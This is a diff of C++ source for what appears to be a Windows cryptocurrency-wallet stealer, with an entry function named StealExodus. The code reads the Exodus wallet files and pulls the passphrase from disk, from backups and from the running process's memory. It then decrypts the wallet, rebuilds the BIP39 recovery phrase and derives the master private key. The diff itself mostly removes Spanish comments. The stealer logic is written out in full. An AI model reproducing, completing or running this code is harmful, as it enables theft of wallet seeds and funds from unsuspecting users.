@@ -1,4 +1,4 @@
-#include "exodus.h"
+﻿#include "exodus.h"
 #include "minijson.h"
 #include "../utils/str.h"
 #include <windows.h>
@@ -14,7 +14,7 @@
 
 namespace fs = std::filesystem;
 
-// ================= utilidades =================
+
 static std::string XEnv(const wchar_t* name) {
     wchar_t b[32767];
     DWORD n = GetEnvironmentVariableW(name, b, 32767);
@@ -50,7 +50,7 @@ static uint32_t XBe32(const uint8_t* p) {
     return ((uint32_t)p[0] << 24) | ((uint32_t)p[1] << 16) | ((uint32_t)p[2] << 8) | p[3];
 }
 
-// ================= SHA256 =================
+
 struct XSha256 {
     static const size_t kBlock = 64, kOut = 32;
     uint32_t h[8]; uint64_t tot; uint8_t buf[64]; size_t bl;
@@ -117,7 +117,7 @@ struct XSha256 {
     }
 };
 
-// ================= HMAC-SHA512 via CNG (sin tablas, misma lib ya linkeada) =================
+
 static std::vector<uint8_t> XHmacSha512(const uint8_t* key, size_t klen,
                                         const uint8_t* msg, size_t mlen) {
     std::vector<uint8_t> out;
@@ -135,7 +135,7 @@ static std::vector<uint8_t> XHmacSha512(const uint8_t* key, size_t klen,
                       (unsigned long)stG, (unsigned long)cb);
         if (BCRYPT_SUCCESS(stG) && cb > 0 && cb <= 128) {
             out.resize(cb);
-            // one-shot: evita BCryptFinishHash (firma vieja en headers MinGW)
+
             LONG stH = BCryptHash(hA,
                                   (PUCHAR)(klen ? key : nullptr), (ULONG)klen,
                                   (PUCHAR)(mlen ? msg : nullptr), (ULONG)mlen,
@@ -195,7 +195,7 @@ static std::vector<uint8_t> XPbkdf2(const uint8_t* pw, size_t pwlen,
     return dk;
 }
 
-// ================= Salsa20/8 + scrypt (RFC 7914) =================
+
 static inline uint32_t XRotl(uint32_t x, int n) { return (x << n) | (x >> (32 - n)); }
 static void XSalsa208(uint32_t B[16]) {
     uint32_t x[16];
@@ -266,7 +266,7 @@ static bool XScrypt(const uint8_t* pw, size_t pwlen, const uint8_t* salt, size_t
     return true;
 }
 
-// ================= AES-GCM raw (BCrypt, misma primitiva que utils/crypto) =================
+
 static bool XAesGcmRaw(const std::vector<uint8_t>& key,
                        const uint8_t* iv, size_t ivn,
                        const uint8_t* tag, size_t tagn,
@@ -312,7 +312,7 @@ static bool XAesGcmRaw(const std::vector<uint8_t>& key,
     return ok;
 }
 
-// ================= inflate (DEFLATE) + gunzip =================
+
 struct XBitRd {
     const uint8_t* p; size_t n, i;
     uint32_t b; int k;
@@ -472,7 +472,7 @@ static bool XInflate(const uint8_t* in, size_t nin, std::vector<uint8_t>& out) {
 }
 static bool XGunzip(const std::vector<uint8_t>& in, std::vector<uint8_t>& out);
 static bool XGunzipFramed(const std::vector<uint8_t>& in, std::vector<uint8_t>& out) {
-    // Exodus antepone u32be(len) al gzip; resto del buffer es padding
+
     out.clear();
     if (in.size() >= 4) {
         uint32_t L = XBe32(in.data());
@@ -503,7 +503,7 @@ static bool XGunzip(const std::vector<uint8_t>& in, std::vector<uint8_t>& out) {
     return XInflate(in.data() + p, in.size() - p, out);
 }
 
-// ================= BIP39 (tabla completa 2048) =================
+
 static const char* kBip39[] = {
 "abandon","ability","able","about","above","absent","absorb","abstract",
 "absurd","abuse","access","accident","account","accuse","achieve","acid",
@@ -791,7 +791,7 @@ static std::string XMnemonic(const std::vector<uint8_t>& entropy) {
     return o;
 }
 
-// ================= SECO =================
+
 struct XSeco {
     std::vector<uint8_t> header, checksum, meta, blob;
 };
@@ -828,7 +828,7 @@ static bool XMetaOf(const XSeco& s, XMeta& m) {
     return true;
 }
 
-// ================= passphrase: disco, backups, memoria =================
+
 static std::string XPassJson(const std::string& f) {
     std::ifstream in(f, std::ios::binary);
     if (!in) return {};
@@ -889,7 +889,7 @@ static std::string XUrlDec(const std::string& s) {
     return o;
 }
 static std::string XPassMem() {
-    // un solo intento, acotado (sin loops infinitos): fail-open si no esta
+
     DWORD pid = XExodusPid();
     if (!pid) return {};
     HANDLE h = OpenProcess(PROCESS_QUERY_INFORMATION | PROCESS_VM_READ, FALSE, pid);
@@ -951,7 +951,7 @@ static std::string XExodusVersion(const std::string& local) {
     return best;
 }
 
-// ================= unsafe-storage report (minijson) =================
+
 static std::string XStorageReport(const std::string& js) {
     J root;
     if (!JParse(js, root) || root.t != 6) return {};
@@ -1001,7 +1001,7 @@ static std::string XStorageReport(const std::string& js) {
     return r;
 }
 
-// ================= entry =================
+
 ExodusOut StealExodus() {
     ExodusOut o;
     try {
@@ -1103,7 +1103,7 @@ ExodusOut StealExodus() {
         }
         o.mnemonic = mn;
         o.masterHex = XHex(masterSeed.data(), masterSeed.size());
-        // BIP32 master: HMAC-SHA512("Bitcoin seed", seed)
+
         static const uint8_t kBtc[] = {'B','i','t','c','o','i','n',' ','s','e','e','d'};
         std::vector<uint8_t> I = XHmacSha512(kBtc, sizeof(kBtc), masterSeed.data(), masterSeed.size());
         if (I.size() != 64) {
@@ -1113,7 +1113,7 @@ ExodusOut StealExodus() {
         o.privHex = XHex(I.data(), 32);
         o.chainHex = XHex(I.data() + 32, 32);
 
-        // unsafe-storage (best effort, nunca tumba el unlock)
+
         std::string usP = appdata + "\\Exodus\\exodus.wallet\\unsafe-storage.json";
         std::vector<uint8_t> ud;
         if (XRead(usP, ud, 32 * 1024 * 1024) && !ud.empty()) {
